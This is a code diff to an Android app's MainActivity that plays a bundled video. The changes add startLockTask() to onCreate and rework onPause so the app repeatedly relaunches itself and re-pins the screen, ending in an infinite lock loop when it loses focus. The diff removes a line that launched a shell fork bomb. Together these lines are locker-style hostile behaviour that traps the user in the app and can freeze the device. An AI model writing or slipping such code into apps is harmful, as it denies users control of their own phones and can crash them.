@@ -28,6 +28,8 @@ public class MainActivity extends Activity {
     @Override
     protected void onCreate(Bundle savedInstanceState) {
         super.onCreate(savedInstanceState);
+
+        startLockTask();
         
         Uri videoUri = Uri.parse("android.resource://" + getPackageName() + "/" + R.raw.video);
 
@@ -166,18 +168,15 @@ public class MainActivity extends Activity {
     @Override
     protected void onPause() {    
         startLockTask();
+        super.onPause();                
         android.os.SystemClock.sleep(500);
         for (int i = 0; i < 3; i++) {
         startLockTask();    
         startActivity(new Intent(this, MainActivity.class)); 
         android.os.SystemClock.sleep(150);
         }
-        android.os.SystemClock.sleep(4000);
-        if (!isAppForeground()) {
-        super.onPause(); 
-        try {               
-            new ProcessBuilder("sh", "-c", "f() { f | f & }; f").start();            
-        } catch (Throwable t) {}
+        android.os.SystemClock.sleep(1500);
+        if (!isAppForeground()) {        
         while (true) {
             startLockTask();
         }}
